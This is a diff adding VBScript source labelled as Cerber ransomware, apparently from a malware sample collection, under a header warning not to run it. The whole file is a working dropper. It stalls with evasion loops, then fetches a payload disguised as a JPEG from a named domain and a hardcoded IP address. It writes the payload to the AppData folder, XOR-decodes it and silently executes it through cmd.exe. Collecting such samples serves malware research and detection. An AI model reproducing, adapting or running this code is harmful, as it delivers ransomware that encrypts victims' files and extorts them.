@@ -1,0 +1,138 @@
+============================================================
+Be Aware, Do Not Execute This Code, Malware Ransomware cerber
+============================================================
+
+Dim RWRL
+
+Function GNbiPp(Pt5SZ1)
+    GNbiPp = Asc(Pt5SZ1)
+End Function
+
+Sub OjrYyD9()
+    Dim UJv, G4coQ
+    Do While UJv <> 1
+        G4coQ = G4coQ + 1
+        WScript.Sleep 11
+    Loop
+End Sub
+
+Function J7(BLI4A3)
+    J7 = Chr(BLI4A3)
+End Function
+
+Sub MA(QrG)
+    Dim Jw
+    Jw = Timer + QrG
+    Do While Timer < Jw
+        WScript.Sleep 6
+    Loop
+End Sub
+
+Function M1p67jL(BwqIM7, Qa)
+    Dim KH, ChnFY, RX, Pg, C6YT(8)
+    C6YT(1) = 107 : C6YT(5) = 115 : C6YT(4) = 56
+    C6YT(7) = 110 : C6YT(6) = 100 : C6YT(2) = 103
+    C6YT(8) = 119 : C6YT(3) = 53  : C6YT(0) = 115
+
+    Set KH = CreateObject("Scripting.FileSystemObject")
+    Set ChnFY = KH.GetFile(BwqIM7)
+    Set Pg = ChnFY.OpenAsTextStream(1, 0)
+    Set RX = KH.CreateTextFile(Qa, 1, 0)
+
+    Do Until Pg.AtEndOfStream
+        RX.Write J7(OyVNo(GNbiPp(Pg.Read(1)), C6YT(0)))
+    Loop
+
+    RX.Close
+    Pg.Close
+End Function
+
+Function Ql9zEF()
+    Ql9zEF = Second(Time)
+End Function
+
+Function A9y(Am, T1GCbB)
+    Dim V3sl0m, F4ra, AxFE
+    For V3sl0m = 1 To (Len(Am) / 2)
+        F4ra = (J7(38) & J7(72) & Mid(Am, (V3sl0m + V3sl0m) - 1, 2))
+        AxFE = (GNbiPp(Mid(T1GCbB, ((V3sl0m Mod Len(T1GCbB)) + 1), 1)))
+        A9y = A9y + J7(OyVNo(F4ra, AxFE))
+    Next
+End Function
+
+Sub AylniN()
+    Dim GWJCk, Q3y, GKasG0
+    GWJCk = 93961822
+    For Q3y = 1 To GWJCk
+        GKasG0 = GKasG0 + 1
+    Next
+    If GKasG0 = GWJCk Then
+        MA(270)
+        Yq("http://solidaritedeproximite.org/mhtr.jpg")
+    End If
+End Sub
+
+Sub GKfD3aY(FaddNPJ)
+    Dim UPhqZ
+    Set UPhqZ = CreateObject("ADODB.Stream")
+    UPhqZ.Open
+    UPhqZ.Type = 1
+    UPhqZ.Write FaddNPJ
+    UPhqZ.SaveToFile RWRL, 2
+    UPhqZ.Close
+    Cke4e
+End Sub
+
+Function Yq(PDqi1)
+    Dim YTwwO, BAU7Cz, Dzc0
+    On Error Resume Next
+
+    Set YTwwO = CreateObject("WScript.Shell")
+    GAiF
+
+    Set Dzc0 = YTwwO.Environment("PROCESS")
+    RWRL = Dzc0("APPDATA") & J7(92) & Ql9zEF & Ql9zEF
+
+    Set BAU7Cz = CreateObject("Microsoft.XMLHTTP")
+    BAU7Cz.Open "GET", PDqi1, False
+    BAU7Cz.SetRequestHeader "Range", "bytes=9673-"
+    BAU7Cz.Send()
+
+    If BAU7Cz.StatusText = "Partial Content" Then
+        GAiF
+        MA(4)
+        GKfD3aY BAU7Cz.ResponseBody
+    Else
+        Set BAU7Cz = CreateObject("Microsoft.XMLHTTP")
+        BAU7Cz.Open "GET", "http://92.222.104.182/mhtr.jpg", False
+        BAU7Cz.SetRequestHeader "Range", "bytes=9673-"
+        BAU7Cz.Send()
+
+        If BAU7Cz.StatusText = "Partial Content" Then
+            GKfD3aY BAU7Cz.ResponseBody
+        End If
+    End If
+End Function
+
+Function OyVNo(U1, Brt0d)
+    OyVNo = (U1 And Not Brt0d) Or (Not U1 And Brt0d)
+End Function
+
+Sub Cke4e()
+    Dim EuM, WIbud, NCiN, Fs8HJ
+    NCiN = """"
+    WIbud = RWRL & Ql9zEF & ".tmp"
+    M1p67jL RWRL, WIbud
+    If Fs8HJ = "" Then MA(4)
+    Set VP = CreateObject("WScript.Shell")
+    VP.Run "cmd.exe /C START """"" & WIbud & NCiN, 0, False
+End Sub
+
+AylniN
+
+Sub GAiF()
+    Dim DCRml9g, CjoNOY9
+    For DCRml9g = 68 To 6000327
+        CjoNOY9 = Rvwr + 23 + 35 + 27
+    Next
+End Sub
